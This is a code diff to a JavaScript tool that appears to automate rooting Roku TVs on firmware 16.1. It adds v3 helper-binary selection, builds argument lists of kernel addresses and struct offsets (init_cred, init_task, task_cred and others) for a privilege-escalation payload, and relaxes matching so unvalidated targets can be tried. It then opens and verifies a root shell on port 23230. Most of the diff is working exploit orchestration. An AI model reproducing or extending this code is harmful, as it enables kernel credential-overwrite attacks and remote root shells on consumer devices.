@@ -28,8 +28,16 @@ export const DCL_MAX_SUFFIX = 117;
 export const DCL_PLACEHOLDER_SIZE = 4 * 1024 * 1024;
 export const ROKU161_ROOT_METHOD = 'dev-portal-dcl-ghostlock';
 export const ROKU161_TARGET_ID = '3930br-16.1.4.1227';
+export const ROKU161_V3_TARGET_ID = '4200x-16.1.4.1227';
 export const ROKU161_ROOT_PORT = 23230;
 export const ROKU161_BUILD = 'AEH.14E01227A';
+export const ROKU161_HELPER_V2 = 'roku161_root_orch3.arm';
+export const ROKU161_HELPER_V3 = 'roku161_root_orch3_v3.arm';
+export function portalHelperName(target) {
+  const rc = target?.root_chain || {};
+  if (rc.helper) return String(rc.helper);
+  return Number(target?.ghostlock_version) === 3 ? ROKU161_HELPER_V3 : ROKU161_HELPER_V2;
+}
 
 const SAFE_COMMAND_RE = /^[A-Za-z0-9 _./:-]+$/;
 const HEX_ADDR_RE = /^0x[0-9a-fA-F]{1,8}$/;
@@ -321,6 +329,18 @@ export function validatePortalRootTarget(target) {
   if (!isHex32(rc.task_comm_offset)) missing.push('root_chain.task_comm_offset');
   if (!rc.helper_md5 || !/^[0-9a-f]{32}$/i.test(String(rc.helper_md5))) missing.push('root_chain.helper_md5');
   if (!Number.isInteger(rc.root_port) || rc.root_port < 1024 || rc.root_port > 65535) missing.push('root_chain.root_port');
+  const glv = Number(target.ghostlock_version);
+  if (glv === 3) {
+    const helper = String(rc.helper || '');
+    if (helper && helper !== ROKU161_HELPER_V3) errors.push('root_chain.helper v3 invalido');
+    if (rc.impl && String(rc.impl) !== 'root_orch3_v3') errors.push('root_chain.impl v3 invalido');
+    if (rc.v_rq !== undefined && rc.v_rq !== null && String(rc.v_rq) !== 'TODO' && !isHex32(rc.v_rq)) missing.push('root_chain.v_rq');
+    if (!Number.isInteger(target.plist_iov) || !Number.isInteger(target.plist_addr_off) || !Number.isInteger(target.plist_namelen)) {
+      missing.push('plist_layout');
+    }
+  } else if (glv === 2 && rc.helper && String(rc.helper) !== ROKU161_HELPER_V2) {
+    errors.push('root_chain.helper v2 invalido');
+  }
   if (Array.isArray(target._todos) && target._todos.length) {
     for (const x of target._todos) if (x && x.field) missing.push(`todo.${x.field}`);
   }
@@ -386,6 +406,12 @@ export function matchRoku161Device(meta, kernelsDoc, { acceptUnvalidated = false
   return { ok: false, target: null, reason: [...new Set(reasons)].join(',') || 'no_match' };
 }
 
+/** Best-effort match of a hidden unvalidated portal target (still requires explicit opt-in). */
+export function matchPortalUnvalidatedCandidate(meta, kernelsDoc) {
+  const m = matchRoku161Device(meta, kernelsDoc, { acceptUnvalidated: true });
+  return m.ok && m.target ? m : { ok: false, target: null, reason: m.reason || 'no_match' };
+}
+
 /**
  * Generic method routing for a device (pure): 16.1+ auto-selects portal,
  * pre-16.1 offers both; strict GhostLock root only when the validated target
@@ -411,7 +437,8 @@ export function evaluatePortalRouting(meta, kernelsDoc) {
     portalRootTargetId: gate.target?.id || null,
     portalRootReason: gate.reason || '',
   });
-  return { ...routing, target: gate.target || null, gate };
+  const unvalidatedMatch = gate.ok ? { ok: false, target: null } : matchPortalUnvalidatedCandidate(effective, doc);
+  return { ...routing, target: gate.target || null, gate, candidate: unvalidatedMatch.ok ? unvalidatedMatch.target : null };
 }
 
 /** Fixed read-only-ish diagnostic commands for the generic uid-33 portal probe. */
@@ -484,7 +511,65 @@ export async function runPortalDclProbe(transport, {
   }
 }
 
+export function roku161RootArgsV3(target) {
+  const rc = target?.root_chain;
+  const off = target?.offsets || {};
+  if (!rc || !off) throw new Error(t('r161ErrTargetInvalid', { reason: 'root_chain/offsets' }));
+  if (!Number.isInteger(rc.root_port) || rc.root_port < 1024 || rc.root_port > 65535) throw new Error(t('r161ErrTargetInvalid', { reason: 'root_chain/root_port' }));
+  const parseU32 = (value, name) => {
+    const s = String(value ?? '').trim();
+    if (!/^0x[0-9a-fA-F]{1,8}$/.test(s)) throw new Error(t('r161ErrTargetInvalid', { reason: `root_chain/${name}` }));
+    return parseInt(s, 16) >>> 0;
+  };
+  const smallOff = (value, name) => {
+    const s = String(value ?? '').trim();
+    if (!/^0x[0-9a-fA-F]{1,8}$/.test(s) && !/^\d+$/.test(s)) throw new Error(t('r161ErrTargetInvalid', { reason: `root_chain/${name}` }));
+    const n = /^0x/i.test(s) ? parseInt(s, 16) : parseInt(s, 10);
+    if (!Number.isFinite(n) || n < 0x40 || n > 0x10000 || (n & 3)) throw new Error(t('r161ErrTargetInvalid', { reason: `root_chain/${name}` }));
+    return n >>> 0;
+  };
+  const intField = (v, name, lo, hi) => {
+    const n = Number(v);
+    if (!Number.isInteger(n) || n < lo || n > hi) throw new Error(t('r161ErrTargetInvalid', { reason: name }));
+    return n;
+  };
+  const pIov = intField(target.plist_iov, 'plist_iov', 0, 8);
+  const pAddr = intField(target.plist_addr_off, 'plist_addr_off', 8, 16);
+  const pLen = intField(target.plist_namelen, 'plist_namelen', (0x10 - pAddr) + 4, 128);
+  if (pAddr + pLen > 0x28 || 0x0c - pAddr < 0) throw new Error(t('r161ErrTargetInvalid', { reason: 'plist_layout' }));
+  const pcpuAddr = parseU32(off.__per_cpu_offset, '__per_cpu_offset');
+  if (pcpuAddr < 0xc0000004) throw new Error(t('r161ErrTargetInvalid', { reason: 'root_chain/__per_cpu_offset' }));
+  const rqCurr = smallOff(off.rq_curr ?? '0x464', 'rq_curr');
+  let vRq = '0x0';
+  const vRaw = String(rc.v_rq ?? '').trim();
+  if (vRaw && vRaw !== 'TODO' && vRaw !== '0' && vRaw !== '0x0') vRq = hexArg(vRaw, 'v_rq');
+  const expectKernel = String(target.kernel ?? '').trim();
+  const expectBuild = String(target.build ?? '').trim();
+  if (!/^[A-Za-z0-9._-]+$/.test(expectKernel)) throw new Error(t('r161ErrTargetInvalid', { reason: 'kernel' }));
+  if (!/^[A-Za-z0-9._-]+$/.test(expectBuild)) throw new Error(t('r161ErrTargetInvalid', { reason: 'build' }));
+  return [
+    String(pIov), String(pAddr), String(pLen),
+    hexArg(off.init_nsproxy, 'init_nsproxy'),
+    hexArg(off.init_cred, 'init_cred'),
+    hexArg(off.init_fs, 'init_fs'),
+    hexArg(rc.init_uts_ns, 'init_uts_ns'),
+    vRq,
+    hexArg(off.runqueues, 'runqueues'),
+    '0x' + ((pcpuAddr - 4) >>> 0).toString(16),
+    '0x' + (rqCurr >>> 0).toString(16),
+    hexArg(off.init_task, 'init_task'),
+    '0x' + smallOff(off.task_fs, 'task_fs').toString(16),
+    '0x' + smallOff(off.task_real_cred, 'task_real_cred').toString(16),
+    '0x' + smallOff(off.task_cred, 'task_cred').toString(16),
+    '0x' + smallOff(rc.task_comm_offset, 'task_comm_offset').toString(16),
+    String(rc.root_port),
+    expectKernel,
+    expectBuild,
+  ];
+}
+
 export function roku161RootArgs(target) {
+  if (Number(target?.ghostlock_version) === 3) return roku161RootArgsV3(target);
   const rc = target?.root_chain;
   const off = target?.offsets || {};
   if (!rc || !off) throw new Error(t('r161ErrTargetInvalid', { reason: 'root_chain/offsets' }));
@@ -794,10 +879,15 @@ export async function runRoku161PortalRoot(transport, {
       if (!allowUnvalidated || !confirmUnvalidated) {
         throw new Error(t('r161ErrDeviceMismatch', { reason: gate.reason || '?' }));
       }
-      if (!derivedTarget) throw new Error(t('r161ErrUnvalidatedNeedsTarget'));
-      const readiness = validatePortalRootTarget(derivedTarget);
+      let cand = derivedTarget;
+      if (!cand) {
+        const um = matchPortalUnvalidatedCandidate(device || {}, kernelsDoc || { targets: [] });
+        if (um.ok) cand = um.target;
+      }
+      if (!cand) throw new Error(t('r161ErrUnvalidatedNeedsTarget'));
+      const readiness = validatePortalRootTarget(cand);
       if (!readiness.ok) throw new Error(t('r161ErrTargetInvalid', { reason: [...readiness.missing, ...readiness.errors].slice(0, 6).join(', ') || 'derived' }));
-      gate = matchRoku161Device(device || {}, { targets: [derivedTarget] }, { acceptUnvalidated: true });
+      gate = matchRoku161Device(device || {}, { targets: [cand] }, { acceptUnvalidated: true });
       if (!gate.ok) throw new Error(t('r161ErrDeviceMismatch', { reason: gate.reason || '?' }));
       target = gate.target;
       unvalidatedTarget = true;
@@ -853,7 +943,7 @@ export async function runRoku161PortalRoot(transport, {
       try { portUp = !!(await transport.probePort({ host, port: rootPort, timeoutMs: 600 })); } catch { portUp = false; }
       if (portUp && /ROOTSHELL_READY/i.test(out)) break;
       if (portUp && nowMs() + 1500 >= deadline) break;
-      if (/ORCH failed|ORCH target not found|ORCH .*patch failed/i.test(out) && !conv.timeout) break;
+      if (/ORCH3? (failed|target not found|.*patch failed)|ORCH3 kernel divergente|ORCH3 build divergente/i.test(out) && !conv.timeout) break;
       await sleep(700);
     }
     result.output = out;
@@ -863,12 +953,13 @@ export async function runRoku161PortalRoot(transport, {
     result.rootVerified = idRes.ok && /uid=0\(root\)|uid=0\b/.test(idRes.output);
     if (!result.rootVerified) throw new Error(t('r161ErrRootVerify', { out: (idRes.output || '').slice(0, 160) || '?' }));
     result.root = true;
-    const kv = await rootShellExec(transport, host, 'uname -r 2>&1; head -n 1 /proc/version 2>&1', { port: rootPort, timeoutMs: 8000 });
+    const kv = await rootShellExec(transport, host, 'cat /etc/build-info 2>&1; uname -r 2>&1; uname -a 2>&1; head -n 1 /proc/version 2>&1', { port: rootPort, timeoutMs: 8000 });
     const kvOut = kv.output || '';
     const kernelOk = kvOut.includes(target.kernel) && (!target.kernel_build || kvOut.includes(target.kernel_build));
-    result.kernelOutput = kvOut.slice(0, 360);
-    result.targetVerified = kernelOk;
-    if (!kernelOk) throw Object.assign(new Error(t('r161ErrKernelVerify', { out: result.kernelOutput || '?' })), { root: true });
+    const buildOk = !target.build || kvOut.includes(target.build) || (!!target.build_suffix && kvOut.includes(target.build_suffix));
+    result.kernelOutput = kvOut.slice(0, 480);
+    result.targetVerified = kernelOk && buildOk;
+    if (!kernelOk || !buildOk) throw Object.assign(new Error(t('r161ErrKernelVerify', { out: result.kernelOutput || '?' })), { root: true });
     result.ok = true;
     stage('root_done');
     log(t('r161LogRootOk', { port: rootPort, kernel: target.kernel }), 'ok');
